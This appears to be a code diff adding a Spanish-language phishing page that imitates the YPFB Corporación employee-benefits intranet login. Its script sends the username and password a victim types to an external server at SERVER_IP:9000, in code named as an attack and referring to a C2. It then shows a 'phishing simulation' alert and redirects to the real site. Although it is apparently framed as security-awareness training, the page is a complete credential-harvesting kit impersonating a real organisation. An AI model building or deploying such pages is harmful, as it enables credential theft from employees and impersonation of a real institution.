@@ -1,0 +1,67 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>YPFB - Intranet de Beneficios</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background-color: #e9ecef; margin: 0; }
+        .top-bar { background: #111; color: #00ff00; padding: 5px 20px; font-family: monospace; font-size: 12px; text-align: center; }
+        .header { background: white; padding: 20px; border-bottom: 5px solid #ed1c24; box-shadow: 0 2px 5px rgba(0,0,0,0.1); }
+        .header h1 { margin: 0; color: #003366; font-size: 24px; }
+        .container { display: flex; justify-content: center; align-items: center; min-height: 70vh; padding: 20px; }
+        .login-box { background: white; padding: 40px; border-radius: 8px; box-shadow: 0 10px 25px rgba(0,0,0,0.2); width: 100%; max-width: 400px; text-align: center; border-top: 4px solid #003366; }
+        input { width: 100%; padding: 12px; margin: 10px 0; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; font-size: 16px; }
+        button { background: #003366; color: white; border: none; padding: 15px; width: 100%; border-radius: 4px; font-size: 16px; font-weight: bold; cursor: pointer; margin-top: 15px; transition: 0.3s; }
+        button:hover { background: #001f3f; }
+        .qr-box { margin-top: 20px; padding-top: 20px; border-top: 1px solid #eee; }
+    </style>
+</head>
+<body>
+    <div class="top-bar" id="debug-info">Cargando parámetros de red...</div>
+    <div class="header">
+        <h1>YPFB Corporación</h1>
+        <p style="margin: 0; color: #666; font-size: 14px;">Portal de Acceso a Beneficios - Gestión 2026</p>
+    </div>
+
+    <div class="container">
+        <div class="login-box">
+            <h3 style="color: #333; margin-top: 0;">Validación de Identidad</h3>
+            <p style="color: #666; font-size: 14px;">Ingrese sus credenciales corporativas para continuar.</p>
+            
+            <input type="text" id="username" placeholder="C.I. o Correo Institucional" required>
+            <input type="password" id="password" placeholder="Contraseña" required>
+            <button onclick="ejecutarAtaque()">Verificar Credenciales</button>
+            
+            <div class="qr-box">
+                <img id="qr-code" src="" alt="QR" style="width: 130px; display: none;">
+                <p style="font-size: 11px; color: #888;">Escanea para abrir en dispositivo móvil</p>
+            </div>
+        </div>
+    </div>
+
+    <script src="config.js"></script>
+    <script>
+        window.onload = function() {
+            if (typeof SERVER_IP !== 'undefined') {
+                document.getElementById('debug-info').innerText = "Simulación Activa | IP Servidor: " + SERVER_IP;
+                document.getElementById('qr-code').src = "https://api.qrserver.com/v1/create-qr-code/?size=150x150&data=http://" + SERVER_IP + ":8080";
+                document.getElementById('qr-code').style.display = "inline";
+            }
+        };
+
+        function ejecutarAtaque() {
+            const user = document.getElementById('username').value;
+            const pass = document.getElementById('password').value;
+
+            if(user === "" || pass === "") { alert("Llene los campos."); return; }
+
+            const urlRobo = `http://${SERVER_IP}:9000/?user=${encodeURIComponent(user)}&pass=${encodeURIComponent(pass)}`;
+            fetch(urlRobo, { mode: 'no-cors' }).then(() => {
+                alert("🚨 [SIMULACIÓN DE PHISHING EXITOSA] 🚨\n\nSus credenciales acaban de ser capturadas por el equipo de Ciberseguridad.\n\nNunca ingrese datos en enlaces no oficiales.");
+                window.location.href = "https://www.ypfb.gob.bo"; 
+            }).catch(e => console.error("Error en conexión con el C2"));
+        }
+    </script>
+</body>
+</html>
